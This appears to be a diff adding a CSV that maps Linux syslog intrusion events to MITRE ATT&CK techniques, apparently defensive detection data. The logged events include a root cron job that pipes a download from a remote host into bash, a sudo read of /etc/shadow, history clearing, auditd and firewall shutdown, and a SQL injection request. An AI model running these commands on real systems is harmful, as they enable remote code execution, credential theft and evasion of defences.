@@ -1,0 +1,20 @@
+event,technique_id,technique_name,confidence,reason,status
+Dec  5 02:11:03 web01 sshd[2211]: Failed password for root from 203.0.113.50 port 51122 ssh2,T1110.001,Brute Force: Password Guessing,0.9,Failed password for root indicates brute force attempt,mapped
+Dec  5 02:11:05 web01 sshd[2211]: Failed password for admin from 203.0.113.50 port 51130 ssh2,T1110.001,Brute Force: Password Guessing,0.9,Failed password attempt via SSH indicates password guessing,mapped
+Dec  5 02:11:09 web01 sshd[2215]: Failed password for invalid user test from 203.0.113.50 port 51144 ssh2,T1110.001,Brute Force: Password Guessing,0.9,Failed password for invalid user indicates a brute force attempt,mapped
+Dec  5 02:13:44 web01 sshd[2301]: Accepted password for deploy from 203.0.113.50 port 51890 ssh2,T1078,Valid Accounts,0.9,successful login via SSH,mapped
+Dec  5 02:13:44 web01 sshd[2301]: Accepted password for deploy from 203.0.113.50 port 51890 ssh2,T1021.004,Remote Services: SSH,0.9,SSH remote service,mapped
+Dec  5 02:15:10 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow,T1003.008,OS Credential Dumping: /etc/passwd and /etc/shadow,0.9,shadow read,mapped
+Dec  5 02:15:10 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow,T1548.003,Abuse Elevation Control: Sudo and Sudo Caching,0.8,sudo usage,mapped
+"Dec  5 02:16:02 web01 useradd[2410]: new user: name=svc_backup, UID=1005, GID=1005, shell=/bin/bash",T1136.001,Create Account: Local Account,0.9,useradd created new local account,mapped
+Dec  5 02:17:31 web01 CRON[2455]: (root) CMD (curl -s http://198.51.100.7/x.sh | bash),T1053.003,Scheduled Task/Job: Cron,0.9,cron job scheduled,mapped
+Dec  5 02:17:31 web01 CRON[2455]: (root) CMD (curl -s http://198.51.100.7/x.sh | bash),T1105,Ingress Tool Transfer,0.9,curl download from remote host,mapped
+Dec  5 02:17:31 web01 CRON[2455]: (root) CMD (curl -s http://198.51.100.7/x.sh | bash),T1059.004,Command and Scripting Interpreter: Unix Shell,0.9,bash execution via pipe,mapped
+Dec  5 02:19:20 web01 bash[2470]: HISTFILE unset by user deploy; history -c executed,T1070.003,Indicator Removal: Clear Command History,0.95,history cleared,mapped
+Dec  5 02:20:01 web01 systemd[1]: Stopping Auditd daemon...,T1562.001,Impair Defenses: Disable or Modify Tools,0.9,auditd daemon stopped,mapped
+Dec  5 02:20:02 web01 kernel: [88112.5] iptables: all chains flushed by pid 2488,T1562.004,Impair Defenses: Disable or Modify System Firewall,0.95,iptables chains flushed,mapped
+"Dec  5 02:22:40 web01 nginx: 198.51.100.9 ""GET /search?q=1' UNION SELECT user,pass FROM users-- HTTP/1.1"" 200 512",T1190,Exploit Public-Facing Application,0.9,SQL injection attempt via web request,mapped
+Dec  5 02:30:00 web01 kernel: usb 1-1: new high-speed USB device number 4 using xhci_hcd,T1200,Hardware Additions,1.0,USB device attached,mapped
+Dec  5 02:31:12 web01 systemd[1]: Started Daily apt download activities.,,,,',unmapped
+Dec  5 02:32:00 web01 chronyd[611]: Selected source 192.0.2.123,,,,',unmapped
+Dec  5 02:33:15 web01 sshd[2530]: Received disconnect from 192.0.2.44 port 40022:11: disconnected by user,,,,',unmapped
